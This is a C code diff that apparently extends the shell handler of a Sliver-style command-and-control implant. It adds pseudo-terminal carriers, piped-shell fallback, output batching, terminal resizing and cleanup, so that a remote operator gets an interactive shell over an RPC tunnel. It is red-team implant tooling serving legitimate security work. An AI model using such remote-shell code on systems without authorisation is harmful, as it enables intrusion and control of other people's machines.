@@ -5,6 +5,11 @@
  *   TunnelData{TunnelID, Data} -> bytes to the child's stdin (no response)
  *   TunnelData{TunnelID, Data} <- child stdout, sent by the reader thread
  *   TunnelData{TunnelID, Closed} -> peer closed, child stdin is closed
+ *
+ * Two carriers exist for the child: pipes (sliver_child_spawn) and a pseudo
+ * terminal (sliver_pty_spawn). ShellReq.EnablePTY picks the PTY when the host can
+ * provide one; every path that cannot falls back to pipes, because the piped
+ * shell is the code path that already ships.
  */
 #include "sliver/rpc.h"
 
@@ -23,6 +28,7 @@
 #include "sliver/log.h"
 #include "sliver/platform.h"
 #include "sliver/proc.h"
+#include "sliver/pty.h"
 
 /* Out-of-order inbound frames kept per tunnel, and the cap for one cached frame.
  * Bounded: a peer that floods ahead of the window must not grow this without
@@ -32,10 +38,19 @@
 
 #define SLIVER_MAX_TUNNELS 8
 #define SLIVER_SHELL_READ_CHUNK 16384
+/* A PTY read is non-blocking: -2 means "nothing yet", so the reader polls. 10 ms
+ * keeps keystroke echo imperceptible while costing a sleeping thread, not a spin
+ * (the pipe path blocks inside read instead). */
+#define SLIVER_SHELL_PTY_POLL_MS 10u
+/* Flush threshold for tunnel output. Above this a burst is cut into several frames on purpose, so a
+ * single frame stays small next to the envelope limit; below it we accumulate. */
+#define SLIVER_SHELL_FLUSH_BYTES 4096u
 
 typedef struct {
   uint64_t id;
   int used;
+  int use_pty;
+  sliver_pty_t pty;
   sliver_child_t *child;
   uint64_t sequence;
   uint64_t read_sequence;
@@ -86,7 +101,8 @@ static shell_tunnel_t *tunnel_find(uint64_t id) {
   return NULL;
 }
 
-static shell_tunnel_t *tunnel_alloc(uint64_t id, sliver_child_t *child) {
+static shell_tunnel_t *tunnel_alloc(uint64_t id, sliver_child_t *child, int use_pty,
+                                    const sliver_pty_t *pty) {
   shell_lock();
   for (size_t i = 0; i < SLIVER_MAX_TUNNELS; ++i) {
     if (!g_tunnels[i].used) {
@@ -94,6 +110,10 @@ static shell_tunnel_t *tunnel_alloc(uint64_t id, sliver_child_t *child) {
       g_tunnels[i].used = 1;
       g_tunnels[i].id = id;
       g_tunnels[i].child = child;
+      g_tunnels[i].use_pty = use_pty;
+      if (use_pty && pty != NULL) {
+        g_tunnels[i].pty = *pty;
+      }
       g_tunnels[i].sequence = 0;
       g_tunnels[i].seq_lock = sliver_mutex_create();
       shell_unlock();
@@ -102,6 +122,33 @@ static shell_tunnel_t *tunnel_alloc(uint64_t id, sliver_child_t *child) {
   }
   shell_unlock();
   return NULL;
+}
+
+/* Frees the carrier of a tunnel that has no reader thread left. The PTY owns its
+ * child process, so closing it is also the terminate. */
+static void tunnel_carrier_free(shell_tunnel_t *t) {
+  if (t->use_pty) {
+    sliver_pty_close(&t->pty);
+  } else if (t->child != NULL) {
+    sliver_child_free(t->child);
+  }
+  t->child = NULL;
+  t->use_pty = 0;
+}
+
+/* Drops a tunnel that never got a reader thread: carrier, lock and slot. */
+static void tunnel_discard(shell_tunnel_t *t) {
+  if (t == NULL) {
+    return;
+  }
+  shell_lock();
+  tunnel_carrier_free(t);
+  if (t->seq_lock != NULL) {
+    sliver_mutex_destroy(t->seq_lock);
+    t->seq_lock = NULL;
+  }
+  memset(t, 0, sizeof(*t));
+  shell_unlock();
 }
 
 /* Releases a tunnel. While its reader thread still runs, ownership of the child
@@ -123,9 +170,7 @@ static void tunnel_release(shell_tunnel_t *t) {
     shell_unlock();
     return;
   }
-  if (t->child != NULL) {
-    sliver_child_free(t->child);
-  }
+  tunnel_carrier_free(t);
   memset(t, 0, sizeof(*t));
   shell_unlock();
 }
@@ -324,10 +369,25 @@ static int tunnel_cache_take(shell_tunnel_t *t, uint64_t seq, unsigned char **da
   return 0;
 }
 
+/* Operator keystrokes to the child, whichever carrier the tunnel uses. A PTY has
+ * no separate stdin: the master is both directions and the peer's close ends at
+ * MsgTunnelClose. */
+static void tunnel_write_input(shell_tunnel_t *t, const void *payload, size_t len) {
+  if (t == NULL || len == 0) {
+    return;
+  }
+  if (t->use_pty) {
+    (void)sliver_pty_write(&t->pty, payload, len);
+  } else if (t->child != NULL) {
+    (void)sliver_child_write(t->child, payload, len);
+  }
+}
+
 static void shell_reader_thread(void *arg) {
   shell_reader_arg_t *r = (shell_reader_arg_t *)arg;
   shell_tunnel_t *t = r->tunnel;
   sliver_child_t *child = t->child;
+  int use_pty = t->use_pty;
   char buf[SLIVER_SHELL_READ_CHUNK + 4];
   size_t carry_len = 0;
 
@@ -337,9 +397,33 @@ static void shell_reader_thread(void *arg) {
     if (t->stop) {
       break;
     }
-    n = sliver_child_read(child, buf + carry_len, SLIVER_SHELL_READ_CHUNK);
-    if (n <= 0) {
-      break;
+    if (use_pty) {
+      n = sliver_pty_read(&t->pty, buf + carry_len, SLIVER_SHELL_READ_CHUNK - carry_len);
+      if (n == -2) {
+        /* Nothing left to read: this is the natural flush point. Sending now keeps a keystroke's
+         * echo at the poll latency while a burst (ls, seq) still travels in ~4 KiB frames instead of
+         * one stream per byte. */
+        if (carry_len != 0) {
+          if (send_tunnel_data(t, buf, carry_len, 0) != 0) {
+            break;
+          }
+          carry_len = 0;
+        }
+        sliver_sleep_ms(SLIVER_SHELL_PTY_POLL_MS);
+        continue;
+      }
+      if (n <= 0) {
+        break; /* 0: EOF (child exited / PTY closed); -1: unusable handle */
+      }
+      if (carry_len + (size_t)n < SLIVER_SHELL_FLUSH_BYTES) {
+        carry_len += (size_t)n;
+        continue; /* keep filling: one frame beats one stream per small read */
+      }
+    } else {
+      n = sliver_child_read(child, buf + carry_len, SLIVER_SHELL_READ_CHUNK);
+      if (n <= 0) {
+        break;
+      }
     }
     total = carry_len + (size_t)n;
     tail = utf8_incomplete_tail((const unsigned char *)buf, total);
@@ -368,14 +452,20 @@ static void shell_reader_thread(void *arg) {
     (void)send_tunnel_close(t);
   }
   /* Kill the child when the reader ends: a shell left behind after `exit` kept a
-   * powershell.exe alive in the process list. */
-  if (child != NULL) {
+   * powershell.exe alive in the process list. Closing the PTY also terminates the
+   * child it owns (ConPTY/close(2) + SIGTERM on POSIX). */
+  if (use_pty) {
+    sliver_pty_close(&t->pty);
+  } else if (child != NULL) {
     sliver_child_terminate(child);
   }
   /* The reader owns the child object while it runs: it is the only thread that
    * may free it (see tunnel_release). */
   shell_lock();
-  if (child != NULL) {
+  if (use_pty) {
+    memset(&t->pty, 0, sizeof(t->pty));
+    t->use_pty = 0;
+  } else if (child != NULL) {
     sliver_child_free(child);
   }
   t->child = NULL;
@@ -441,7 +531,10 @@ static size_t build_shell_argv(const char *requested, const char *argv[4], char 
 #else
   (void)requested;
   (void)argv;
-  (void)snprintf(path_buf, cap, "%s", "/bin/sh");
+  /* bash first: /bin/sh is dash on Debian/Kali, which has no line editor and turns the arrow keys
+   * into literal escape text. Fall back to /bin/sh when bash is not installed. */
+  (void)snprintf(path_buf, cap, "%s",
+                 sliver_fs_exists("/bin/bash") ? "/bin/bash" : "/bin/sh");
   return 0;
 #endif
 }
@@ -449,6 +542,8 @@ static size_t build_shell_argv(const char *requested, const char *argv[4], char 
 int sliver_rpc_handle_shell(const sliver_envelope_t *req, sliver_buf_t *out) {
   sliver_shell_req_t sr;
   sliver_child_t *child = NULL;
+  sliver_pty_t pty;
+  int use_pty = 0;
   shell_tunnel_t *t;
   shell_reader_arg_t *arg;
   uint32_t pid = 0;
@@ -458,6 +553,7 @@ int sliver_rpc_handle_shell(const sliver_envelope_t *req, sliver_buf_t *out) {
   size_t argc;
   char err[256];
 
+  memset(&pty, 0, sizeof(pty));
   if (sliver_shell_req_decode(req->data, req->data_len, &sr) != 0) {
     return -1;
   }
@@ -470,10 +566,34 @@ int sliver_rpc_handle_shell(const sliver_envelope_t *req, sliver_buf_t *out) {
   }
   argc = build_shell_argv(sr.path, argv, shell_path, sizeof(shell_path));
   err[0] = '\0';
-  if (sliver_child_spawn(shell_path, argv, argc, &child, &pid) != 0) {
-    (void)snprintf(err, sizeof(err), "shell %.*s: cannot start (err %lu)", (int)(sizeof(err) / 2), shell_path,
-                   sliver_child_last_error());
-    return sliver_shell_encode(out, shell_path, 0, 0, 0, err);
+  /* EnablePTY asks for a terminal instead of pipes. A host without ConPTY, one
+   * whose ConPTY does not carry the child's stdio, or a failing spawn must not
+   * cost the operator the shell: fall back to the piped carrier and say which one
+   * was used in the response's EnablePTY field. */
+  if (sr.enable_pty) {
+    uint16_t rows = (uint16_t)(sr.rows > 0xffffu ? 0xffffu : sr.rows);
+    uint16_t cols = (uint16_t)(sr.cols > 0xffffu ? 0xffffu : sr.cols);
+    if (!sliver_pty_available()) {
+      LOG_INFO("shell: no usable PTY on this host, falling back to pipes");
+    } else if (sliver_pty_spawn(shell_path, argv, argc, rows, cols, &pty) == 0) {
+      use_pty = 1;
+      pid = pty.pid;
+      /* Report what the terminal actually got: the request carries 0x0 when the console cannot
+       * measure its own window, and the platform layer then applies 80x24. Logging the request made
+       * a working PTY look like it was 0 columns wide. */
+      LOG_INFO("shell: PTY %ux%u for %s (pid=%u)%s", (unsigned)(cols != 0 ? cols : 80),
+               (unsigned)(rows != 0 ? rows : 24), shell_path, pid,
+               (cols != 0 && rows != 0) ? "" : " [console sent no size, 80x24 default]");
+    } else {
+      LOG_INFO("shell: no PTY for %s, falling back to pipes", shell_path);
+    }
+  }
+  if (!use_pty) {
+    if (sliver_child_spawn(shell_path, argv, argc, &child, &pid) != 0) {
+      (void)snprintf(err, sizeof(err), "shell %.*s: cannot start (err %lu)",
+                     (int)(sizeof(err) / 2), shell_path, sliver_child_last_error());
+      return sliver_shell_encode(out, shell_path, 0, 0, 0, err);
+    }
   }
   id = next_tunnel_id();
   /* The client allocates the tunnel id and sends it in ShellReq (field 8); we
@@ -482,31 +602,42 @@ int sliver_rpc_handle_shell(const sliver_envelope_t *req, sliver_buf_t *out) {
   if (sr.tunnel_id != 0) {
     id = sr.tunnel_id;
   }
-  t = tunnel_alloc(id, child);
+  t = tunnel_alloc(id, child, use_pty, &pty);
   /* INFO on purpose: an operator debugging "shell is silent" needs to see, without
    * --debug, whether the tunnel was opened and whether keystrokes reached stdin. */
-  LOG_INFO("shell: tunnel %llu opened (path=%s pid=%u)", (unsigned long long)id, shell_path, pid);
+  LOG_INFO("shell: tunnel %llu opened (path=%s pid=%u pty=%d)", (unsigned long long)id, shell_path,
+           pid, use_pty);
   if (t == NULL) {
-    sliver_child_terminate(child);
-    sliver_child_free(child);
+    if (use_pty) {
+      sliver_pty_close(&pty);
+    } else if (child != NULL) {
+      sliver_child_terminate(child);
+      sliver_child_free(child);
+    }
     return sliver_shell_encode(out, sr.path, 0, pid, 0, "shell: tunnel table full");
   }
   arg = (shell_reader_arg_t *)calloc(1, sizeof(*arg));
-  if (arg != NULL) {
-    arg->tunnel = t;
-    t->thread_running = 1;
-    /* The reader thread owns `arg` and the child object until it exits. */
-    sliver_thread_t *th = sliver_thread_create(shell_reader_thread, arg);
-    if (th == NULL) {
-      t->thread_running = 0;
-      free(arg);
-      LOG_WARN("shell: cannot start reader thread");
-    } else {
-      sliver_thread_detach(th);
-    }
+  if (arg == NULL) {
+    /* No reader means no one to drain or own the carrier: release it here instead
+     * of leaving a PTY/child behind with an open tunnel slot. */
+    LOG_WARN("shell: cannot allocate the reader argument");
+    tunnel_discard(t);
+    return sliver_shell_encode(out, sr.path, 0, pid, 0, "shell: no memory for the reader thread");
+  }
+  arg->tunnel = t;
+  t->thread_running = 1;
+  /* The reader thread owns `arg` and the child object until it exits. */
+  sliver_thread_t *th = sliver_thread_create(shell_reader_thread, arg);
+  if (th == NULL) {
+    t->thread_running = 0;
+    free(arg);
+    LOG_WARN("shell: cannot start reader thread");
+    tunnel_discard(t);
+  } else {
+    sliver_thread_detach(th);
   }
   LOG_DEBUG("shell: %s pid=%u tunnel=%llu", sr.path, pid, (unsigned long long)id);
-  return sliver_shell_encode(out, sr.path, 0, pid, id, NULL);
+  return sliver_shell_encode(out, sr.path, use_pty, pid, id, NULL);
 }
 
 int sliver_rpc_handle_tunnel_data(const sliver_envelope_t *req, sliver_buf_t *out) {
@@ -599,9 +730,10 @@ int sliver_rpc_handle_tunnel_data(const sliver_envelope_t *req, sliver_buf_t *ou
     for (k = 0; k < ready_count; ++k) {
       if (ready_len[k] != 0) {
         const void *payload = (k == 0 && ready[k] == NULL) ? td.data : ready[k];
-        (void)sliver_child_write(t->child, payload, ready_len[k]);
+        tunnel_write_input(t, payload, ready_len[k]);
       }
-      if (ready_closed[k]) {
+      if (ready_closed[k] && !t->use_pty) {
+        /* A PTY has no separate stdin to close; the peer's MsgTunnelClose ends it. */
         sliver_child_close_stdin(t->child);
       }
       free(ready[k]); /* NULL for the frame that came in this call */
@@ -630,11 +762,36 @@ int sliver_rpc_handle_tunnel_close(const sliver_envelope_t *req, sliver_buf_t *o
 }
 
 int sliver_rpc_handle_shell_resize(const sliver_envelope_t *req, sliver_buf_t *out) {
-  (void)req;
-  /* The server awaits a response on the same envelope id (unary RPC): answer with
-   * an empty message, otherwise the client times out. Piped shells ignore the
-   * size, ConPTY support comes later. */
+  sliver_shell_resize_req_t rr;
+  shell_tunnel_t *t;
   (void)out;
+  /* The server awaits a response on the same envelope id (unary RPC): answer with
+   * an empty message, otherwise the client times out. A piped shell has no size
+   * to change, so the request is accepted and ignored there. */
+  if (sliver_shell_resize_req_decode(req->data, req->data_len, &rr) != 0) {
+    return 0;
+  }
+  t = tunnel_find(rr.tunnel_id);
+  if (t == NULL) {
+    LOG_DEBUG("shell: resize for unknown tunnel %llu", (unsigned long long)rr.tunnel_id);
+    return 0;
+  }
+  if (!t->use_pty) {
+    LOG_DEBUG("shell: resize ignored on pipe tunnel %llu", (unsigned long long)t->id);
+    return 0;
+  }
+  {
+    uint16_t rows = (uint16_t)(rr.rows > 0xffffu ? 0xffffu : rr.rows);
+    uint16_t cols = (uint16_t)(rr.cols > 0xffffu ? 0xffffu : rr.cols);
+    int rc = sliver_pty_resize(&t->pty, rows, cols);
+    if (rc == 0) {
+      LOG_INFO("shell: tunnel %llu resized to %ux%u", (unsigned long long)t->id, (unsigned)cols,
+               (unsigned)rows);
+    } else {
+      LOG_WARN("shell: resize of tunnel %llu to %ux%u failed", (unsigned long long)t->id,
+               (unsigned)cols, (unsigned)rows);
+    }
+  }
   return 0;
 }
 
